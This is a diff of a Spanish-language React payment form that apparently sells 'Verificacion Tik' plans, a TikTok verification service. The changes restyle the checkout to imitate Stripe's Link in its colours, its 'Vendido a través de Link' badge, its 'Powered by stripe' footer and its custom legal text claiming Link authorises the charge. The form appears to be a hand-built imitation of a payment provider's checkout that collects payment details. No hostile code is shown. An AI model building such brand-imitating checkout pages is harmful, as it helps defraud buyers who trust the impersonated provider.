-                  <span className="shrink-0 rounded-[6px] border border-[#dcdcdc] px-[8px] py-[5px] text-[14px] leading-none text-[#8a8a8a]">Opcional</span>
+                <div className="mt-[9px] flex gap-[9px]">
+                  <div className="min-w-0 flex-1 overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
+                    <input id="ps-city" type="text" placeholder="Ciudad" value={city}
+                      onChange={(e) => setCity(e.target.value)}
+                      autoComplete="address-level2" maxLength={60} className="ps-field" />
+                  </div>
+                  <div id="ps-zip" className={`w-[104px] shrink-0 overflow-hidden rounded-[8px] border bg-white ${field === "zip" ? "border-[#df1b41]" : "border-[#e0e0e0] focus-within:border-[#a8a8a8]"}`}>
+                    <input id="ps-zip-input" type="text" placeholder="C.P." value={zip}
+                      onChange={(e) => setZip(e.target.value.toUpperCase())}
+                      autoComplete="postal-code" inputMode="numeric" maxLength={10} aria-invalid={field === "zip"}
+                      className="ps-field" />
+                  </div>
                 </div>
 
-                <div className="border-t border-[#e5e5e5]">
-                  <input id="ps-city" type="text" placeholder="Ciudad" value={city}
-                    onChange={(e) => setCity(e.target.value)}
-                    autoComplete="address-level2" maxLength={60}
-                    className="h-[44px] w-full bg-transparent px-[13px] text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
+                <div className="mt-[9px] overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
+                  <div className="flex h-[46px] items-center gap-[9px] pl-[11px] pr-[9px]">
+                    <span className="flex shrink-0 items-center gap-[5px] text-[14px] text-[#111]">
+                      <span className="text-[17px] leading-none">{country.flag}</span>
+                      <span className="tabular-nums text-[#6b6b6b]">+{country.dial}</span>
+                    </span>
+                    <input id="ps-phone" type="tel" placeholder={country.placeholder} value={phone}
+                      onChange={(e) => setPhone(e.target.value.replace(/[^\d\s-]/g, "").slice(0, 15))}
+                      autoComplete="tel" inputMode="tel"
+                      className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#111] outline-none placeholder:text-[#9b9b9b]" />
+                  </div>
                 </div>
 
-                <div id="ps-zip" className="border-t border-[#e5e5e5]">
-                  <input id="ps-zip-input" type="text" placeholder="Código postal" value={zip}
-                    onChange={(e) => setZip(e.target.value.toUpperCase())}
-                    autoComplete="postal-code" inputMode="numeric" maxLength={10} aria-invalid={field === "zip"}
-                    className="h-[44px] w-full bg-transparent px-[13px] text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
-                </div>
-              </div>
-
-              <label className="mt-[18px] flex cursor-pointer items-start gap-[12px]">
-                <span className="relative mt-[2px] flex h-[19px] w-[19px] shrink-0 items-center justify-center">
-                  <input type="checkbox" checked={save} onChange={(e) => setSave(e.target.checked)}
-                    className="peer h-[19px] w-[19px] cursor-pointer appearance-none rounded-[4px] border border-[#c9c9c9] bg-white transition-colors checked:border-[#111] checked:bg-[#111]" />
-                  <Check className="pointer-events-none absolute h-3 w-3 text-white opacity-0 peer-checked:opacity-100" strokeWidth={3.4} />
-                </span>
-                <span className="text-[16px] leading-[1.42] text-[#1a1a1a]">
-                  Guardar mi información de pago para futuras compras
-                </span>
-              </label>
-
-              <div className="-mx-[16px] mt-[16px] flex items-center gap-[14px] border-t border-[#e5e5e5] px-[16px] pb-[14px] pt-[18px]">
-                <span className="flex h-[15px] w-[15px] shrink-0 items-center justify-center rounded-full border-[1.5px] border-[#c9c9c9] bg-white" aria-hidden="true" />
-                <span className="flex items-center gap-[9px] text-[16px] text-[#1a1a1a]">
-                  <span className="flex h-[17px] items-center rounded-[3px] border border-[#111] bg-white px-[4px]">
-                    <AppleGlyph size={11} />
-                    <span className="ml-[1px] text-[11px] font-medium leading-none tracking-[-0.03em]">Pay</span>
+                <label className="mt-[14px] flex cursor-pointer items-start gap-[10px]">
+                  <span className="relative mt-[2px] flex h-[19px] w-[19px] shrink-0 items-center justify-center">
+                    <input type="checkbox" checked={save} onChange={(e) => setSave(e.target.checked)}
+                      className="peer h-[19px] w-[19px] cursor-pointer appearance-none rounded-[4px] border border-[#c9c9c9] bg-white transition-colors checked:border-[#00d66f] checked:bg-[#00d66f]" />
+                    <Check className="pointer-events-none absolute h-3 w-3 text-white opacity-0 peer-checked:opacity-100" strokeWidth={3.4} />
                   </span>
-                  Apple Pay
-                </span>
+                  <span className="text-[14px] leading-[1.42] text-[#4a4a4a]">
+                    Guardar mi información de pago
+                  </span>
+                </label>
               </div>
+
+              <button type="button" onClick={openApple}
+                className="flex w-full items-center gap-[12px] border-t border-[#e0e0e0] px-[13px] py-[14px] text-left">
+                <Radio on={false} />
+                <ApplePayBadge />
+                <span className="text-[16px] text-[#111]">Apple Pay</span>
+              </button>
             </div>
 
             {error && (
@@ -1032,46 +1068,40 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
               </p>
             )}
 
-            <div className="mt-[20px] overflow-hidden rounded-[10px] border border-[#e5e5e5]">
-              <div className="px-[13px] pb-[13px] pt-[13px]">
-                <p className="mb-[6px] text-[14.5px] text-[#1a1a1a]">Número de teléfono</p>
-                <div className="flex h-[44px] items-center gap-[9px] rounded-[9px] border border-[#e5e5e5] pl-[10px] pr-[9px]">
-                  <span className="flex shrink-0 items-center gap-[5px] text-[14px] text-[#1a1a1a]">
-                    <span className="text-[17px] leading-none">{country.flag}</span>
-                    <span className="tabular-nums text-[#6b6b6b]">+{country.dial}</span>
-                  </span>
-                  <input id="ps-phone" type="tel" placeholder={country.placeholder} value={phone}
-                    onChange={(e) => setPhone(e.target.value.replace(/[^\d\s-]/g, "").slice(0, 15))}
-                    autoComplete="tel" inputMode="tel"
-                    className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
-                  <span className="shrink-0 rounded-[6px] border border-[#dcdcdc] px-[8px] py-[5px] text-[14px] leading-none text-[#8a8a8a]">Opcional</span>
-                </div>
-              </div>
-              <p className="border-t border-[#e5e5e5] px-[13px] py-[13px] text-[14.5px] leading-[1.55] text-[#4a4a4a]">
-                Al proporcionar mi número de teléfono, acepto crear una cuenta y guardar mi información de pago en Link, sujeto a las{" "}
-                <button type="button" onClick={() => setLegal("terms")} className="underline decoration-[#1a1a1a]/60 underline-offset-[3px]">Condiciones</button> y la{" "}
-                <button type="button" onClick={() => setLegal("privacy")} className="underline decoration-[#1a1a1a]/60 underline-offset-[3px]">Política de privacidad</button>.
-              </p>
-            </div>
-
-            <p className="mt-[24px] px-[11px] text-center text-[15.5px] leading-[1.55] text-[#4a4a4a]">
-              Al confirmar, autorizas a Banner TikTok a cobrar {price} por el plan {plan.name} en {currency} a la tasa de cambio indicada o a la vigente en el momento de la facturación.
-            </p>
-
             <button type="submit"
-              className="mt-[22px] flex h-[54px] w-full items-center justify-center rounded-[8px] bg-[#5b4ce0] text-[18px] font-medium text-white transition-all duration-150 hover:bg-[#4f42d0] active:scale-[0.995]">
-              Pagar {price}
+              className="mt-[18px] flex h-[54px] w-full items-center justify-center rounded-[10px] bg-[#14e07a] text-[17px] font-semibold text-[#0a2540] transition-all duration-150 hover:bg-[#0fd873] active:scale-[0.995]">
+              Suscribirse
             </button>
 
-            <p className="mt-[24px] flex items-center justify-center gap-[16px] text-[16px] text-[#4a4a4a]">
-              <span className="flex items-center gap-[6px]">
-                Powered by <span className="text-[18px] font-bold tracking-[-0.05em] text-[#1a1a1a]">stripe</span>
-              </span>
-              <span className="h-[21px] w-px bg-[#d5d5d5]" />
-              <button type="button" onClick={() => setLegal("terms")}>Condiciones</button>
-              <button type="button" onClick={() => setLegal("privacy")}>Privacidad</button>
+            <p className="mt-[18px] text-center text-[14px] leading-[1.55] text-[#5c5c5c]">
+              Si te suscribes, aceptas las{" "}
+              <button type="button" onClick={() => setLegal("terms")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Condiciones</button> y la{" "}
+              <button type="button" onClick={() => setLegal("privacy")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Política de privacidad</button> de Link.
+              Además, autorizas a Link a que te cobre por el pago descrito en {currency} a la tasa de cambio que se muestra o que esté vigente al momento de la facturación.
             </p>
+
+            <p className="mt-[14px] text-center text-[14px] leading-[1.55] text-[#5c5c5c]">
+              Verificacion Tik proporciona este servicio conforme a sus{" "}
+              <button type="button" onClick={() => setLegal("terms")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Condiciones</button> y su{" "}
+              <button type="button" onClick={() => setLegal("privacy")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Política de privacidad</button>.
+            </p>
+
+            <div className="mt-[18px] flex justify-center">
+              <span className="flex items-center gap-[8px] rounded-full border border-[#e0e0e0] bg-white px-[14px] py-[9px] text-[14px] text-[#111]">
+                Vendido a través de <LinkGlyph small />
+              </span>
+            </div>
           </div>
+
+          <p className="mt-[16px] flex items-center justify-center gap-[14px] px-[17px] text-[13px] text-[#7a7a7a]">
+            <span className="flex items-center gap-[5px]">
+              <Lock className="h-3 w-3" strokeWidth={2} /> Pago cifrado
+            </span>
+            <span className="h-[14px] w-px bg-[#dcdcdc]" />
+            <span className="flex items-center gap-[5px]">
+              Powered by <span className="text-[15px] font-bold tracking-[-0.05em] text-[#111]">stripe</span>
+            </span>
+          </p>
         </form>
       </div>
 
@@ -1111,7 +1141,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                         const on = currency === cur;
                         return (
                           <button key={cur} type="button" onClick={() => setCurrency(cur)}
-                            className={`flex h-[46px] items-center justify-center gap-2 rounded-[10px] text-[16px] ${on ? "border-[1.5px] border-[#5b4ce0] bg-[#5b4ce0]/8 text-[#1a1a1a]" : "bg-[#f4f4f4] text-[#1a1a1a]"}`}>
+                            className={`flex h-[46px] items-center justify-center gap-2 rounded-[10px] text-[16px] ${on ? "border-[1.5px] border-[#00d66f] bg-[#00d66f]/8 text-[#1a1a1a]" : "bg-[#f4f4f4] text-[#1a1a1a]"}`}>
                             <span>{cur === "USD" ? "🇺🇸" : country.flag}</span>{cur}
                           </button>
                         );
@@ -1143,7 +1173,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                   <p className="text-[#8a8a8a]">Última actualización: {new Date().toLocaleDateString()}</p>
                   {legal === "terms" ? (
                     <>
-                      <p>Al agregar una forma de pago autorizas a Banner TikTok a guardar los datos de la tarjeta para las compras que realices dentro del servicio.</p>
+                      <p>Al agregar una forma de pago autorizas a Verificacion Tik a guardar los datos de la tarjeta para las compras que realices dentro del servicio.</p>
                       <p>El cargo se efectúa únicamente cuando confirmas la compra. El plan se cobra una sola vez y no se renueva automáticamente.</p>
                       <p>La entrega del servicio es digital y comienza dentro del plazo indicado en el plan contratado.</p>
                       <p>Si el cobro falla, se intentará con la siguiente forma de pago disponible en tu cuenta. Puedes actualizar o eliminar la tarjeta en cualquier momento.</p>
@@ -1165,7 +1195,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
 
             <div className="border-t border-[#ececec] px-4 py-3">
               <button type="button" onClick={() => setLegal(null)}
-                className="h-[46px] w-full rounded-[12px] bg-[#f2f2f2] text-[16px] font-semibold text-[#5b4ce0] active:bg-[#e6e6e6]">
+                className="h-[46px] w-full rounded-[12px] bg-[#f2f2f2] text-[16px] font-semibold text-[#00a94f] active:bg-[#e6e6e6]">
                 Listo
               </button>
             </div>
